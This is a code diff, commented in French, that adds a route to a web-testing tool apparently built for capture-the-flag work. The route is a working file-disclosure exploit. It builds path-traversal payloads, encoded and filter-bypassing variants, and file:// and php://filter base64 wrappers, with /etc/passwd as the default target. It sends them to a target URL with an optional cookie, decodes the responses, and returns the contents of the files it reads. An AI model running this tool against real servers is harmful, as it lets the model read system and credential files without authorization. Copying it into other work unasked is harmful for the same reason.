@@ -1820,3 +1820,97 @@ async def sensitive_files_route(body: SensitiveFilesBody):
     verdict = (f"{len(hits)} chemin(s) exposé(s)." + (f" Flag trouvé : {flags[0]}" if flags else "")
                if hits else "Aucun des chemins sensibles courants n'est exposé (statut 200).")
     return {"verdict": verdict, "exposes": hits, "flag_candidates": flags, "sondes": len(_SENSITIVE_PATHS)}
+
+
+# ════════════════════════════════════════════════════════════════════════
+# Lecture de fichier distant : se connecter à un serveur et tenter de lire un
+# fichier qu'on ne devrait pas voir (LFI, traversée de répertoire, wrappers
+# php://filter, file://). Renvoie le CONTENU trouvé, pas juste une détection.
+# ════════════════════════════════════════════════════════════════════════
+import base64 as _b64
+
+_PASSWD_RE = re.compile(r"^[a-z_][a-z0-9_-]*:[^:]*:\d+:\d+:", re.M)
+
+
+class ReadRemoteFileBody(BaseModel):
+    url_template: str            # contient {PAYLOAD} à l'emplacement du chemin
+    target_file: str = "/etc/passwd"
+    method: str = "GET"
+    data_template: str | None = None
+    cookie: str | None = None
+    via_caido: bool = False
+
+
+def _file_read_variants(target: str) -> list[str]:
+    rel = target.lstrip("/")
+    out = [target, rel]
+    for d in range(1, 9):
+        out.append("../" * d + rel)
+    for d in range(2, 7):
+        out.append("..%2f" * d + rel)       # traversée encodée
+    out.append("....//" * 4 + rel)           # contournement de filtre naïf
+    out.append("file://" + target)
+    out.append(f"php://filter/convert.base64-encode/resource={target}")
+    out.append(f"php://filter/convert.base64-encode/resource={rel}")
+    seen, uniq = set(), []
+    for p in out:
+        if p not in seen:
+            seen.add(p); uniq.append(p)
+    return uniq
+
+
+def _looks_like_file(target: str, text: str) -> bool:
+    if "passwd" in target:
+        return bool(_PASSWD_RE.search(text))  # preuve forte exigée, pas de repli
+    low = text.lstrip()[:400].lower()
+    if low.startswith(("<!doctype", "<html")) and "root:" not in text:
+        return False
+    return len(text.strip()) > 0
+
+
+@router.post("/read-remote-file")
+async def read_remote_file_route(body: ReadRemoteFileBody):
+    """Tente de lire `target_file` sur la cible via plusieurs techniques
+    (chemin direct, traversée ../ et encodée, php://filter base64, file://)
+    et renvoie le premier contenu plausible, décodé si besoin."""
+    if "{PAYLOAD}" not in body.url_template:
+        raise HTTPException(400, "l'URL doit contenir {PAYLOAD} à l'emplacement du nom de fichier (ex: ?page={PAYLOAD})")
+    hdrs = {"Cookie": body.cookie} if body.cookie else {}
+    attempts, best = [], None
+    async with web_tools.make_client(body.via_caido) as client:
+        # référence : un chemin bidon, pour reconnaître la réponse « normale »
+        # et ne pas crier victoire quand le paramètre est simplement ignoré.
+        base_payload = f"zz_nonexistent_{secrets.token_hex(4)}_zz"
+        base_url = body.url_template.replace("{PAYLOAD}", base_payload)
+        base_data = body.data_template.replace("{PAYLOAD}", base_payload) if body.data_template else None
+        base_resp, _e, _err = await web_tools.send_request(client, base_url, body.method, base_data, hdrs, None)
+        baseline = (base_resp.text if base_resp is not None else "").strip()
+        for p in _file_read_variants(body.target_file):
+            url = body.url_template.replace("{PAYLOAD}", p)
+            data = body.data_template.replace("{PAYLOAD}", p) if body.data_template else None
+            resp, _elapsed, err = await web_tools.send_request(client, url, body.method, data, hdrs, None)
+            if err or resp is None:
+                attempts.append({"payload": p, "erreur": err}); continue
+            text = resp.text
+            decoded, via = text, "direct"
+            if p.startswith("php://filter"):
+                try:
+                    decoded = _b64.b64decode(re.sub(r"\s", "", text)).decode("latin1"); via = "php://filter (base64)"
+                except Exception:  # noqa: BLE001
+                    decoded = text
+            differs = decoded.strip() != baseline
+            hit = _looks_like_file(body.target_file, decoded) and differs
+            found = web_tools.find_flag_hints(decoded)
+            row = {"payload": p, "status": resp.status_code, "taille": len(text), "plausible": hit}
+            if found["flags"]:
+                row["flag"] = found["flags"][0]
+            attempts.append(row)
+            if hit and best is None:
+                best = {"payload": p, "technique": via, "contenu": decoded[:4000],
+                        "flag_candidates": found["flags"]}
+    if best:
+        verdict = (f"Fichier lu via {best['technique']} ({best['payload']})."
+                   + (f" Flag : {best['flag_candidates'][0]}" if best.get("flag_candidates") else ""))
+        return {"verdict": verdict, **best, "essais": attempts}
+    return {"verdict": f"Aucune technique n'a permis de lire {body.target_file} (regarde les essais : un statut 200 inhabituel peut quand même valoir le coup).",
+            "essais": attempts}
